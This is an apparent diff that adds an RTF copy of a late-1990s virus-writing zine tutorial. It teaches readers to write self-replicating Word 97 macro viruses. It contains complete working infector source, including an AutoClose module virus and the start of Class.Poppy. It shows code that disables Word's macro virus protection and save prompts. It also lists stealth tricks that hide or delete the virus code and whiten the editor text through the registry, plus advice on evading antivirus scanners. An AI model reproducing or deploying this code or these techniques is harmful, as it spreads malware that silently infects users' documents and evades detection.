@@ -1,0 +1,1297 @@
+{\rtf1\ansi\ansicpg1252\deff0{\fonttbl{\f0\fmodern\fprq1\fcharset0 Courier New;}}
+{\colortbl ;\red192\green192\blue192;}
+\viewkind4\uc1\pard\cf1\lang3079\f0\fs16 =-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[\b LineZer0 Network 99\b0 ]=-=\par
+                                                      ?    ?    ?        \par
+                                                        ?  ____  \par
+                                                          /    \\ ?\par
+      \b A phreaky macro primer v0.1                     \b0 ?  / \\ _  \\  ?\par
+      .by jackie / Metaphase                            ( .\b o o\b0 .  ) ___\par
+                                                      __/   ^    \\/   \\\par
+                                                     /  \\___o____      \\\par
+=-=[ \b Word 97 \b0 ]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=\par
+\par
+     .Introduction to Word macros\par
+     .The 'Word' basics \par
+     .Infection hooks for Word\par
+     .The basic Word module macro \par
+     .Infection technics for Word\par
+     .Stealth technics for Word\par
+     .The basic Word class macro\par
+     .Class macro advanced technics\par
+                               \par
+   [ \b Music\b0  ]\par
+ \par
+     .Life of agony .The river runs red \par
+     .Life of agony .Ugly\par
+     .Ryker's .Payback time\par
+     .The Matrix .Soundtrack\par
+     .Nailbomb .Point Black\par
+\par
+\par
+\b .Introduction to Word macros\par
+\b0\par
+    Finally we start here...hehe...well what can I say? Word macros are the\par
+most common sort of macros. You need to know that Word has a template where\par
+you can store your personal setting, etc.  and of course your macros.  This\par
+template gives you some kind of resistance in Word.  So if your macro is in\par
+the active document, for infection it first checks if it is not already in-\par
+stalled in the  template and infects it.  If  it is already in the template\par
+nothing  will happen.  If the template  carries our  macro it checks if the\par
+document is  already infected  and if not  it infects it.  This is the main\par
+activity of a macro bug. Of course there can also be a payload or whatever,\par
+but more on this later.\par
+\par
+    In Word you have much more control over the program as in any other one\par
+of the Office package.  You can change complete menu function,  for example\par
+to show a message  box when you open a document or whatever.  Nearly every-\par
+thing is possible in Word. You have also complete access to the registry!!!\par
+\par
+    Ok, before we go to the next chapter, start Word and press 'ALT + F11'.\par
+You are now in the Editor of Word.  Excel and PowerPoint have the same one.\par
+Top left you will see the project explorer, if not press 'CTRL + R' to open\par
+it. Now you see two things in: First the 'Normal'-project and the 'Project'\par
+-project.  Doubleclick on the second one  to open the tree of the VBProject\par
+of the document.  You see now 'Microsoft Word Objects'.  There is the class\par
+stored that comes  with every Word document.  In this class object nowadays\par
+all macros are coded,  but first we start with the  basics so now to  add a\par
+module now,  right click on 'Project' - project and 'Insert -> Module'. Now\par
+we have a module added!  Bwaha,  let us start with some coding for you!  If\par
+you have coded VB before go to the next chapter, else read on.\par
+\par
+    Double click on the new added module. Place the cursor in the big right\par
+window. Now type in:\par
+\par
+\tab Sub MyFirstVBAProcedure()\par
+\tab\par
+\tab\tab Msgbox "Heya, you are coding VBA!"\par
+\par
+\tab End Sub\par
+\par
+    Place the cursor within the procedure and press 'F5'. This command will\par
+start the debugger. Take  look at this nice message box and play a bit with\par
+that and take a look on the syntax. Next we will do another example:\par
+\par
+\tab Sub MySecondVBAProcedure()\par
+\par
+\tab\tab With Assistant.NewBalloon\par
+\tab\tab     .Icon = msoIconAlert\par
+\tab\tab     .Animation = msoAnimationGetArtsy\par
+\tab\tab     .Heading = "Attention!"\par
+\tab\tab     .Text = "Today I turn into a martian!"\par
+\tab\tab     .Show\par
+\tab\tab End With\par
+\par
+\tab End Sub\par
+\par
+     This little  procedure will  show you the nice assistant of Office. Ok\par
+play a bit with this two procedures and then continue with our guide!\par
+\par
+\par
+\b .The 'Word' basics\par
+\b0\par
+    Phew .. you finally reached the basics...well kewl that you are reading\par
+now this  here.  Let's  start.  First install  the Word help  file for VBA,\par
+because it will be a good reference for you. It contains a lot of examples.\par
+If you are not sure about a command, place the cursor on it and press 'F1'.\par
+This will start the  help for this command.  Ok some of the basic  commands\par
+are:\par
+\par
+\par
+\tab On Error Resume Next\par
+\par
+    This  command takes care about  all errors that could  happen while our\par
+macro is executed.  If an error happens,  VBA will try to  execute the next\par
+command in our macro. \par
+\par
+\par
+\tab Options.VirusProtection = False\par
+\par
+   Have you ever opened a document which contains a macro? Did you see this\par
+dialog box which asks you if you want to activate the macros?  This command\par
+turns this dialog box off. We need this command that our macro does not get\par
+the  attention of the victim  and that he does  not realize  that  all  his\par
+documents are infected with your macro bug. So this command is really basic\par
+every macro virus use it. The next command is also a very very common one.\par
+\par
+\par
+\tab Options.SaveNormalPrompt = False\par
+\par
+   As you already heard there is a template in word which we want to infect\par
+and for that we change the  template so it needed to be saved.  If the user\par
+now closes Word after our  macro has infected him,  Word asks him to prompt\par
+the changes in the template.  'Normal' users won't  think about a virus but\par
+it is better to avoid as much as unnormal actions in Word.  So this command\par
+turns off the prompting.  If the user exits Word the template will be saved\par
+without prompting, otherwise Word would ask.\par
+\par
+\par
+\tab Application.EnableCancelKey =  wdCancelDisabled\par
+\par
+     First you have to know that you can stop the execution of any macro by\par
+pressing ESC. So if the user does this, our macro will show errors and that\par
+is not good. Use this little command to disable the ESC key. So there is no\par
+bypass key anymore until you deactivate this option again.\par
+\par
+\par
+\tab Application.DisplayAlerts = wdAlertsNone\par
+\par
+  This command turns off any alerts. If something not common happens really\par
+nothing will happen. This command will be active until you deactivate it.\par
+\par
+\par
+\tab Application.DisplayStatusBar = False\par
+\par
+    While you are coding and coding  you will always see that the statusbar\par
+in Word shows what you do,  like when you save the document after infection\par
+the statusbar will show the saving process. To avoid it, we make the status\par
+bar invisible. So our macro won't get the users attention.\par
+\par
+\par
+      Application.ScreenUpdating = False\par
+\par
+    This command will disable the screen updating and speed up our macro.\par
+\par
+\par
+    All commands you see here  have one purpose,  to avoid to get the close\par
+attention of the  user.  What's the use  when your  macro gets  immediately\par
+detected by the user? Damn, nothing will happen.  This commands help you to\par
+spread and increase lifetime of your virus. All this commands are also used\par
+in nearly every macro,  so if you look at  source codes you  will find this\par
+commands. There is only one problem for you. This commands are scan strings\par
+for virus scanner so you have  to use kind of anti heuristics which will be\par
+explained later.  If you don't know what  scan strings are  here is a short\par
+description:  Virus scanners,  especially for macro,  search the macro code\par
+for common virus commands like the ones above.  If the scanner finds two or\par
+more it detects your macro as a virus,  but there are a  few tricks to fool\par
+the scanners. ;)\par
+\par
+    Here is now a little simple graphic to explain you the way of a macro.\par
+\par
+  .------------.       .------------.\par
+  |  Document  |       |  Template  |       A  document  infected  with our\par
+  .------------.  ---> `------------\'b4       macro and a  'clean'  template.\par
+  |   Macro    |                            Now  the  macro  stored  in the\par
+  `------------\'b4                            document  trys  to  infect  the\par
+                                            template.  First  it  checks if\par
+                                            it is already  installed if not\par
+                                            install!\par
+\par
+  .------------.        .-----------.\par
+  |  Document  |        |  Template |       Our macro infected document has\par
+  .------------.  --->  .-----------.       now infected the template. Both\par
+  |   Macro    |        |   Macro   |       contain now the virulant macro.\par
+  `------------\'b4        `-----------\'b4       \par
+\par
+\par
+   The same what you see here will happen if the template infects a 'clean'\par
+document but in the other way round. Just exchange the names in the graphic\par
+or do your own...;) j/k.\par
+\par
+\par
+\b .Infection hooks for Word\par
+\b0\par
+    What the hell are infection hooks?  Infection hooks  are the thing that\par
+make your macro execute  when the hook gets active.  In Word there are five\par
+important hooks for module  and two special for class  but to this two more\par
+later.  This hooks are triggers.  The code stored in  this hook gets active\par
+when some special action happens.  This can be opening, closing a file, add\par
+a new file, starting of Word and closing of Word.  Here are the five common\par
+hooks:\par
+\par
+\par
+\tab Sub AutoOpen()\par
+\tab Sub AutoClose()\par
+\tab Sub AutoNew()\par
+\tab Sub AutoExec()*\par
+\tab Sub AutoExit()*\par
+\par
+\i\tab * This ones are used especially for the template\par
+\i0\par
+\par
+ -Sub AutoOpen()-\par
+\par
+   Like the name says the code will be executed when the document is opened\par
+or in template you open a document.  If the document is infected it trys to\par
+infect the template while opening  and if the template  is infected it trys\par
+to infect the opened document.  Maybe a bit confusing  but you will  get in\par
+real soon.\par
+\par
+ -Sub AutoClose()-\par
+\par
+    It the same as AutoOpen but while closing. The code will be executed if\par
+you close a file.\par
+\par
+ -Sub AutoNew()-\par
+\par
+    If a template is infected it will try  to infect also all new documents\par
+you create.\par
+\par
+ -Sub AutoExec() & Sub AutoExit()-\par
+\par
+    This two are only used for the template. The first one gets active when\par
+Word is started and the second one you exit Word. The best use this two for\par
+payloads or whatever.\par
+\par
+\par
+\tab Private Sub Document_Open()\par
+\tab Private Sub Document_Close()\par
+\tab\par
+    This two are used for class infectors but more to them later.\par
+\par
+    If you did  understand everything  until here,  I hope so,  we will now\par
+start with our first macro bug!\par
+\par
+\par
+\b .The basic Word module macro\par
+\b0\par
+    Heja, the time has arrived, finally a working macro .. hehe. First here\par
+is the complete source code,  after that I walk  through the whole code and\par
+explain every command. Have phun!\par
+\par
+\i ---[ code starts here ]----------------------------------------------------\par
+\i0\par
+Sub AutoClose()\par
+\par
+On Error Resume Next\par
+\par
+Application.DisplayAlerts = wdAlertsNone\par
+Application.EnableCancelKey = wdCancelDisabled\par
+Application.DisplayStatusBar = False\par
+Options.VirusProtection = False\par
+Options.SaveNormalPrompt = False\par
+\par
+Set Doc = ActiveDocument.VBProject.VBComponents\par
+Set Tmp = NormalTemplate.VBProject.VBComponents\par
+\par
+Const ExportSource = "c:\\jackie.sys"\par
+Const VirusName = "AIGTMV"\par
+\par
+Application.VBE.ActiveVBProject.VBComponents(VirusName).Export ExportSource\par
+\par
+For i = 1 To Tmp.Count\par
+    If Tmp(i).Name = VirusName Then TmpInstalled = 1\par
+Next i\par
+\par
+For j = 1 To Doc.Count\par
+    If Doc(j).Name = VirusName Then DocInstalled = 1\par
+Next j\par
+\par
+If TmpInstalled = 0 Then\par
+    Tmp.Import ExportSource\par
+    NormalTemplate.Save\par
+End If\par
+\par
+If DocInstalled = 0 Then\par
+    Doc.Import ExportSource\par
+    ActiveDocument.SaveAs ActiveDocument.FullName\par
+End If\par
+\par
+Msgbox "Word instructional macro by jackie", 0, "Word.APMP"\par
+\par
+End Sub\par
+\par
+\i ---[ code ends here ]------------------------------------------------------\par
+\i0\par
+    If you didn't  understand something  it doesn't matters  because now we\par
+will walk through every line of code.\par
+\par
+---------------------------------------------------------------------------\par
+Sub AutoClose()\par
+---------------------------------------------------------------------------\par
+\par
+    Every macro starts with a sub,  better called procedure. Like you heard\par
+before the AutoClose is executed every  time a document gets closed.  So if\par
+a document is infected with our macro it will try to infect the template if\par
+you close it.\par
+\par
+---------------------------------------------------------------------------\par
+On Error Resume Next\par
+---------------------------------------------------------------------------\par
+\par
+    If some error happens  try to execute the next one.  It helps us not to\par
+stuck in code if a command doesn't work.\par
+\par
+---------------------------------------------------------------------------\par
+Application.DisplayAlerts = wdAlertsNone\par
+Application.EnableCancelKey = wdCancelDisabled\par
+Application.DisplayStatusBar = False\par
+Options.VirusProtection = False\par
+Options.SaveNormalPrompt = False\par
+---------------------------------------------------------------------------\par
+\par
+    Here you see the four basic  commands explained above.  The first turns\par
+off the display of errors,  the second disables the cancel key,  the thirth\par
+hides the status bar of Word, fourth turns off virus protection, last turns\par
+off the prompting of saving  normal template.  This commands  take place in\par
+99% of macro viruses.\par
+\par
+---------------------------------------------------------------------------\par
+Set Doc = ActiveDocument.VBProject.VBComponents\par
+Set Tmp = NormalTemplate.VBProject.VBComponents\par
+---------------------------------------------------------------------------\par
+\par
+    Hmm .. the next one is a bit complicated for you  if you are a complete\par
+newbie in programming. Ok, we need the object 'ActiveDocument.VBProject.VB-\par
+Components'  often in our macro,  to save code we set this  object into the\par
+variable  'Doc' . The same for the template.  This object  variables are no\par
+need!  They are not necessary but if you want to save time and code use it.\par
+\par
+---------------------------------------------------------------------------\par
+Const ExportSource = "c:\\jackie.sys"\par
+Const VirusName = "AIGTMV"\par
+---------------------------------------------------------------------------\par
+\par
+    Here we set two constants  that stay the  same in the whole macro.  The\par
+first one is the source file for the  export of our virus code.  The second\par
+one is the name  of the  module that we are using.  We always  stay in this\par
+module so the name won't change. Short...is the name of the module.\par
+\par
+---------------------------------------------------------------------------\par
+Application.VBE.ActiveVBProject.VBComponents(VirusName).Export ExportSource\par
+---------------------------------------------------------------------------\par
+\par
+    This command exports the content of the virus module.  The code will be\par
+saved in the  file set in the constant  'ExportSource'.  This means for our\par
+macro that all macro code will be stored in 'c:\\jackie.sys'.\par
+\par
+---------------------------------------------------------------------------\par
+For i = 1 To Tmp.Count\par
+    If Tmp(i).Name = VirusName Then TmpInstalled = 1\par
+Next i\par
+---------------------------------------------------------------------------\par
+\par
+    This nice little for ... next loop checks if our virus  has already in-\par
+fected the  normal template.  First make a loop from  one to the  number of\par
+Visual Basic components in the template.  Compare if the name of the actual\par
+component is the same as our macros. If yes set the variable 'TmpInstalled'\par
+true. If not make the next loop.\par
+\par
+---------------------------------------------------------------------------\par
+For j = 1 To Doc.Count\par
+    If Doc(j).Name = VirusName Then DocInstalled = 1\par
+Next j\par
+---------------------------------------------------------------------------\par
+\par
+    Like you see this is the same as  above but to check if the document is\par
+already infected.\par
+\par
+---------------------------------------------------------------------------\par
+If TmpInstalled = 0 Then\par
+    Tmp.Import ExportSource\par
+    NormalTemplate.Save\par
+End If\par
+---------------------------------------------------------------------------\par
+\par
+    If we are not installed in  the normaltemplate  then first  import  our\par
+virus from  the sourcecode file  'c:\\jackie.sys'  then after that save  the\par
+changes in the template.  This lines will not be executed if we are already\par
+installed!\par
+\par
+---------------------------------------------------------------------------\par
+If DocInstalled = 0 Then\par
+    Doc.Import ExportSource\par
+    ActiveDocument.SaveAs ActiveDocument.FullName\par
+End If\par
+---------------------------------------------------------------------------\par
+\par
+    Same as the installation for the template but with one change.  We save\par
+the document as it's full name. So Word won't ask for the name.  If it is a\par
+new document it will be save as 'Doc1.doc' ex. If it has been already saved\par
+it will be saved under it's original name.\par
+\par
+---------------------------------------------------------------------------\par
+Msgbox "Word instructional macro by jackie", 0, "Word.APMP"\par
+---------------------------------------------------------------------------\par
+\par
+    Hehe ... this is our little payload.  It just pops up a little box with\par
+the above contents.\par
+\par
+---------------------------------------------------------------------------\par
+End Sub\par
+---------------------------------------------------------------------------\par
+\par
+    As you  heard a macro starts with  'Sub .... ()'  and now  it ends with\par
+'End Sub'. Every sub does this...hehe.\par
+\par
+\par
+    So this is your first macro bug now. This is a very very poor macro, no\par
+stealth, etc ... only for the purpose of this tutorial ... hehe. Try it and\par
+play a bit with the code, it is a fully working macro bug!  Like you see it\par
+is really no big problem to write such little macros.  If you didn't under-\par
+stood something read it again (hehe) and continue then with the guide.\par
+\par
+\par
+\b .Infection technics for Word\par
+\b0\par
+    In this chapter of our guide we will take a close look on the different\par
+infection and checking  routines.  It is very important to find always some\par
+kind of new infection technics because  the Antivirus scene does not sleep!\par
+First I will explain the very common import/export method.  There are older\par
+ones, but the don't work under SR-1 anymore. ( SR-1 was the service release\par
+of microsoft to stop the macro viruses ).\par
+\par
+\par
+\i  .Import/Export\par
+\i0\par
+This method was the first technic discovered after the release of SR-1. Hmm\par
+VicodinES was the one who wrote the first SR-1 compatible,  just to mention\par
+the guy who did the most for macro coding scene.(Hi Mr.Vic, where are you?)\par
+The concept is,  to export (write) our source code into an external file on\par
+the hd and then on infection, when we need the source code again, import it\par
+from this file. See the example code:\par
+\par
+ ActiveDocument.VBProject.VBComponents("jackie").Export "c:\\jackie.sys"\par
+\par
+This command  will save the whole code in the component  'jackie'  into the\par
+file 'c:\\jackie.sys'. Later we use this command to import (read) the source\par
+code from the file again.\par
+\par
+ NormalTemplate.VBProject.VBComponents.Import "c:\\jackie.sys"\par
+\par
+What you think?  This command  imports our source code.  The VBA enviroment\par
+will automatically create a module called 'jackie' and import our code then\par
+in this component.  This method is nearly used in every module macro virus.\par
+Nowadays there are nearly no module macros anylonger, because nearly every-\par
+one writes class macros. More on this later.\par
+\par
+\par
+\i  .Add From File\par
+\i0\par
+First to the infection  technic which is used by class macros.  This one is\par
+taken  from  the very first  class object  infector,  written by VicodinES.\par
+First we export the source code into an external file.\par
+\par
+ ActiveDocument.VBProject.VBComponents.Item(1).Export "c:\\class.sys"\par
+\par
+This command exports the code of the class  object ('ThisDocument') of Word\par
+into the file 'c:\\class.sys'. Notice that\par
+\par
+ ActiveDocument.VBProject.VBComponents(1).Export "c:\\class.sys"\par
+\par
+would have the same result. Also notice that '1' is always the class module\par
+'ThisDocument'.  Ok we have now the code exported to an external file.  For\par
+the infection of a class object we  need to import it into the class object\par
+again. This is done by this command\par
+\par
+ NormalTemplate.VBProject.VBComponents(1).CodeModule _\par
+  .AddFromFile "c:\\class.sys"\par
+\par
+This command inserts our viral code  into the class  object of the template\par
+in Word,  but there is a problem  which is solved easily.  When you compare\par
+the two exported files,  'jackie.sys' and 'class.sys', you will see that in\par
+the class file Word will add four internal  lines which will be imported on\par
+infection.  So we need to delete these four lines.  Use this command to cut\par
+them\par
+\par
+ NormalTemplate.VBProject.VBComponents(1).CodeModule.DeleteLines 1,4\par
+ \par
+This command will delete the first four lines which we don't need. That you\par
+see what I mean if have here the four lines which will be added to the code\par
+automatically.\par
+\par
+ VERSION 1.0 CLASS\par
+ BEGIN\par
+   MultiUse = -1  'True\par
+ END\par
+\par
+We don't need this lines, they will only force an error, so we delete them.\par
+\par
+\par
+\i .Add From String/Insert Lines\par
+\i0\par
+Let's take a look at another  infection technic,  which I use in general in\par
+my macro bugs. First we save the whole viral code in a variable and then we\par
+add our code to the template/document through this string variable.  Take a\par
+look at this command, which saves the whole code from line one to twenty in\par
+the variable 'OurCode'\par
+\par
+ OurCode = ThisDocument.VBProject.VBComponents(1).CodeModule.Lines(1,20)\par
+\par
+Ha, you know what 'ThisDocument' means? Na? Well it refers to the template/\par
+document, in which the current code is located. So you don't have to choose\par
+where the code is located,  Word does it for you.  You can also use instead\par
+\par
+ OurCode = MacroContainer.VBProject.VBComponents(1).CodeModule.Lines(1,20)\par
+\par
+which would have the same effect, MacroContainer is similar to ThisDocument\par
+just use what you like better. In the bracket after 'Lines' you have to put\par
+the number of lines you  want to store into the variable.  The first number\par
+is the line in which we start,  normaly line number one.  The second one is\par
+how many lines.  So in our case,  the code from line one  until line twenty\par
+will be saved in variable ' OurCode '. So now we need to add this code into\par
+our target to infect. Use this command\par
+\par
+ NormalTemplate.VBProject.VBComponents(1).CodeModule.AddFromString OurCode\par
+\par
+to add our code to the class object of normal template. Another command and\par
+the same effect would be\par
+\par
+ NormalTemplate.VBProject.VBComponents(1).CodeModule.InsertLines 1, OurCode\par
+\par
+which would insert all the code in the variable in the first line of normal\par
+template's class object.  Whatever, use the command you like better. If you\par
+don't understand a thing,  just re-read it and when you will come away from\par
+theory you will understand it. Now we come to a more or less important part\par
+of macro bugs, the stealth.\par
+\par
+    Well, now we take a look on the methods or technics we can check if our\par
+macro virus is already present.  First for module infection we can check if\par
+our module is present.  This can be done with a few commands or routines. I\par
+will show you here two different for modules. Well the first one we already\par
+saw in our first macro bug in the last chapter. Use the following code.\par
+\par
+ For x = 1 to Normaltemplate.VBProjects.VBComponents.Count\par
+\tab If Normaltemplate.VBProject.VBComponents(x).Name = "Virus" Then _\par
+       NormalInfected = True\par
+ Next       \par
+\par
+    As I explained in chapter 2.4 this piece of code does a for - next loop\par
+from 1 to the number of Visual Basic components in the template of Word. So\par
+use 'ActiveDocument' instead of 'Normaltemplate' to check the infection for\par
+the document. If the name is equal to our name, 'Virus', then set our check\par
+variable to 'True'.  Continue loop until last component.  Ok, next piece of\par
+code is a bit smaller but has the same result. Let's see how it is done.\par
+\par
+ If Len(Normaltemplate.VBProject.VBComponents("Virus").Name) = 0 Then _\par
+  NormalInfected = True\par
+\par
+    What we do here,  is to check the length of  the viral module  with the\par
+name 'Virus'. If the length is zero then the component doesn't exist and we\par
+set our check variable to 'True'. As you may can immagine the code to check\par
+the document would just contain 'ActiveDocument'. Fine.\par
+\par
+    As you see it is easy to check if we are infected, you may find another\par
+method to check this, but this are the common ones. Well you have to remem-\par
+ber that you HAVE to find new ones,  because AV community won't sleep!  ;-)\par
+Ok, now we leave module infection checks alone and go on with class infect-\par
+ion checking, which you will need later, but explained here.\par
+\par
+    First method to check class  infection is to count  the number of lines\par
+in template or document and see if the number is similar to our viral code.\par
+This method was used in the first know class macro 'Class.Poppy'.  The code\par
+to check this would be similar to this.\par
+\par
+ If Normaltemplate.VBProject.VBComponents(1).CodeModule _\par
+ .CountOfLines = 23 Then NormalInfected = True\par
+\par
+    For the document, as you already may know ;-) just use 'ActiveDocument'\par
+instead of 'Normaltemplate'. Another method to check for a previous infect-\par
+ion is  to make a marker in your code.  In the following example we use the\par
+string 'Marker' as our infection marker. Here is the code.\par
+\par
+ If Normaltemplate.VBProject.VBComponents(1).CodeModule _\par
+  .Lines(1,1) = "'Virus" Then NormalInfected = True\par
+\par
+    Well, here we  check if the first line of  code in the class  module in\par
+the template of Word is equal to our marker  ' Virus '. If it is we set our\par
+check variable to 'True'. And of course you can put the marker in every li-\par
+ne you want,  just change the settings then.  Again exchange the the object\par
+to check for the document.\par
+\par
+\par
+\b .Stealth technics for Word\par
+\b0\par
+\i  .Simple Stealth\par
+\i0\par
+    Stealth, that on the menu today.  First a little  theory about stealth.\par
+Like the name says, stealth helps that the user doesn't notice our presence\par
+We can disable special stealth menus, etc.  There can be very basic, simple\par
+Stealth, and much more advanced stealh. We will look first on the more easy\par
+versions of stealth. In Word we can intercept the execution of some actions\par
+like the activation of the  visual basic editor that we are working in.  So\par
+if the user presses 'ALT+F11' we can intercept this.  Or we can disable the\par
+menus in Word, but first a look on simple interception.  If you put these 2\par
+lines into your code\par
+\par
+ Sub ViewVBCode()\par
+ End Sub\par
+\par
+    you will intercept that the visual basic editor is  shown when the user\par
+wants to take a look at some code. This will be noticed by the user, so you\par
+can add some kind of error code into it, like\par
+\par
+ Sub ViewVBCode()\par
+  MsgBox "Unexcpected error",16\par
+ End Sub\par
+\par
+    to show  the user a fake  error message.  Just think for your own faked\par
+error message. The important stealth menus for Word that you need to inter-\par
+cept, are:\par
+\par
+\par
+\tab ViewVBCode\par
+\tab ViewCode\par
+\tab ToolsMacro\par
+\tab FileTemplates\par
+\par
+\par
+\i  .ViewVBCode\par
+\i0\par
+    This routine is called when the user presses 'ALT+F11' or clicks on the\par
+menu entries.\par
+\par
+\i  .ViewCode\par
+\i0\par
+    Has the same function as first one, to disable the visual basic editor.\par
+This one is executed if the user presses on the little icon on the toolbox.\par
+\par
+\i  .ToolsMacro\par
+\i0\par
+    The very basic stealth,  this routine is triggered  if the user presses\par
+'ALT+F8' or clicks on Tools/Macro. In this popup window all macros are dis-\par
+played,  except the ones in  the class  area.  Class macro have a so called\par
+build in stealth.\par
+\par
+\i  .FileTemplates\par
+\i0\par
+    This routine is started if the user tries to organize the macros in the\par
+template. Like in ToolsMacro, class macros won't be displayed.\par
+\par
+\par
+    Next we will take a look on how to disable menus. This stealth more im-\par
+portant for class macros than the interception of menus. In this method, we\par
+disable the menu items. The command to disable the item 'Macro' in the menu\par
+'Tools' would be\par
+\par
+ CommandBars("Tools").Controls("Macro").Enabled = False\par
+\par
+which will disable the menu. To be language independent use\par
+\par
+ CommandBars("Tools").Controls(12).Enabled = False\par
+\par
+This will  disalbe the twelved  item of the menu tools.  Just find out what\par
+menu you want to disable. You can also delete the whole menu item with this\par
+\par
+ CommandBars("Tools").Controls(12).Delete\par
+\par
+The menu is then deleted remember not disabled!\par
+\par
+\par
+    Now a look on more advanced  stealth.  There are a lot  of really great\par
+stealth concepts,  some are easy but powerful,  some are more  complicated.\par
+At least the have the same result, to help you to keep your macro unnoticed\par
+by the infected user.\par
+\par
+\par
+\i  .Advanced Stealth\par
+\i0\par
+    Advanced Stealth,  first I must say that I never thought about advanced\par
+in my creations,  because I think that a basic stealth is enough and for my\par
+class viruses,  I never use any kind of stealth except of the build in one.\par
+So I looked  around some source  codes from different writers,  and I found\par
+here some  pretty good stealth technics.  I like to thank people  like Lord\par
+Arz, who is retired from virus scene (We miss you! Good Luck in your doing)\par
+or F0re, which did some great stealth technics for Word.\par
+\par
+    First technic here is by Lord Arz, taken from W97M.Lizard. Theory: This\par
+macro intercepts the execution of the macro dialog. If the user presses the\par
+shortcut  'ALT+F8'  or clicks on the menu,  this routine first exports it's\par
+code  into a temporary file called 'Lizard.bas' into the current directory.\par
+Then  it deletes it's module  from the template of Word.  After that Lizard\par
+displays  the Macro dialog and does a loop in code while the dialog is dis-\par
+played. If the user closes the dialog again, the code will go on. After the\par
+user closed it, Lizard imports itself again into the template. Then it del-\par
+etes the temporary source code file.\par
+\par
+ Sub ToolsMacro()\par
+\par
+  NormalTemplate.VBProject.VBComponents("Lizard").Export "Lizard.bas"\par
+\par
+\i Export the source into the file 'lizard.bas'...\par
+\i0\par
+  Application.OrganizerDelete NormalTemplate.FullName, "Lizard", _\par
+      wdOrganizerObjectProjectItems\par
+\par
+\i Delete 'Lizard' from the macros in the normal template...\par
+\i0\par
+  While Dialogs(wdDialogToolsMacro).Display\par
+  Wend\par
+\par
+\i Show the dialog and wait til it is closed again...\par
+\i0\par
+  NormalTemplate.VBProject.VBComponents.Import "Lizard.bas"\par
+\par
+\i Import 'lizard' again...\par
+\i0\par
+  Kill "Lizard.bas"\par
+\par
+\i Delete the source of lizard...\par
+\i0\par
+ End Sub\par
+\par
+    As you see this is a good technic, but may you improve the code that it\par
+also hides the macros  in the document if it is infected and the user wants\par
+to see the dialog.  Just think a bit and you will find a way to do it. Just\par
+change some commands :) Now some code which does also deleting, but not the\par
+whole module, but it's code. This code was used in W97M/VBS.Bogus published\par
+in LineZer0 Network Zine #1. There you can take a look on the whole source.\par
+So, let us take a look at the code.\par
+\par
+ Sub ViewVBCode()\par
+\par
+ On Error Resume Next\par
+ NormalTemplate.VBProject.VBComponents("yoz").CodeModule.DeleteLines 1, 167\par
+\par
+\i This command here  deletes the  lines from  the module 'yoz'.  For using in\par
+class infectors use '1' instead of 'yoz'.\par
+\i0\par
+ ActiveDocument.VBProject.VBComponents("yoz").CodeModule.DeleteLines 1, 167\par
+\par
+\i Same as above but this time in the document.\par
+\i0\par
+ NormalTemplate.Saved = True\par
+ ActiveDocument.Saved = True\par
+\par
+\i These two commands are very important for this stealth. They tell Word that\par
+the doc/temp is already saved.  So when you close it,  it won't ask you for\par
+saving.\par
+\i0\par
+    If you use this technic,  you must hope that  the user will not save it\par
+after  he looked at the code,  otherwise our code is lost.  May you improve\par
+the first technic from Lizard that you can use it in your class object,  or\par
+whatever. Ok, now the kewlest stealth I have ever seen, written by Lord Arz\par
+and the code was also published in LineZer0 Network Zine #1.  This is a bit\par
+more advanced. Simple with the biggest effect. When you look at your visual\par
+basic editor,  you see that the font colour is black,  but what about if we\par
+set this colour to white? Right the user won't see any code in! As you see,\par
+there is no option in the editor,  so we have to access direct into windows\par
+registry.  This is a gewd feature of Word, you can directly access the reg-\par
+istry!\par
+\par
+\par
+ System.PrivateProfileString("", _\par
+  "HKEY_CURRENT_USER\\Software\\Microsoft\\VBA\\Office", _\par
+  "CodeBackColors") = "1 1 1 1 1 1 1 1 1 1 1 1 1 1 1 1"    \par
+\par
+\i Change the colour of code to white when it is selected.\par
+\i0\par
+ System.PrivateProfileString("", _\par
+  "HKEY_CURRENT_USER\\Software\\Microsoft\\VBA\\Office", _\par
+  "CodeForeColors") = "1 1 1 1 1 1 1 1 1 1 1 1 1 1 1 1 1"\par
+\par
+\i Change the general colour of the code.\par
+\i0\par
+\par
+    I know that are lots of technics for stealth, but I never found it much\par
+interessting so if you need stealth,  try to code your own perfect stealth.\par
+I know that  there is less done in  stealth technics so maybe you will find\par
+a good stealth technic, just use your immagination. At the end of this part\par
+I just want to say,  the better your stealth, the longer your creation will\par
+stay unnoticed. Be inspired by this technics.\par
+\par
+\par
+\b .The basic Word class macro\par
+\b0\par
+    Hi there, are you awake or sleeping?  Hope you are alive! ;)  So before\par
+you continue with this part,  I recommend you to toy around with the module\par
+infections first,  to get all  the basics.  Without them you  copy just the\par
+code here and write a macro.  Kewl,  then you are one of those lamers which\par
+gave macro  such a bad name,  just hacking other macros.  Try to understand\par
+the basics then go on, use your immagination and write gewd macros!  If you\par
+think  it's ok to write lack macros,  then FUCK YOU BURN THIS TUTORIAL!  VX\par
+scene doesn't need such people,  but if you don't think it's ok to be lame,\par
+then feel free and read on! You have to understand my reaction,  because if\par
+you look at  www.avpve.com  into the macro  section you will see that there\par
+are too much macros by lamers which sended there creation to AVP just to be\par
+on the AVPVE site, fuck this lamers! Never forget, don't send your creation\par
+to any AV firm! It's lame.  You don't want to be lame or? So read on to get\par
+out of this phase.\par
+\par
+    Ok, let's come now to the class infection. What is a class object? Easy\par
+if you take a look at your visual basic editor,  then you will find a thing\par
+called 'ThisDocument'. This is our class object. Every document or template\par
+has this class inside, so it should be a kewl idea to infect such an object\par
+or what you think? Before we start we will do some theory.  First you can't\par
+have the  same public routines  in class objects.  If you have for example,\par
+'Sub AutoOpen()' as a hook in the document, then you can't have this one in\par
+the template.  You have to change it to  'Sub AutoClose()'  or whatever you\par
+like.  As you see the term 'Sub ... ()' is public. To avoid this changes we\par
+can use private routines or better say  'Subs' ,  but more on this later in\par
+advanced class technics.  So now I have here  for you the  very first class\par
+macro ever, borrowed from VicodinES, thanks! This is the code from the doc!\par
+\par
+\par
+\i ---[ code starts here ]----------------------------------------------------\par
+\i0\par
+'W97/Class.Poppy.A\par
+'Word 97 Class Object Infector\par
+'First Ever Class Object Infetor\par
+\par
+Sub AutoOpen()\par
+ \par
+On Error GoTo out\par
+ \par
+Options.VirusProtection = False\par
+\par
+Options.SaveNormalPrompt = False\par
+ \par
+Options.ConfirmConversions = False\par
+\par
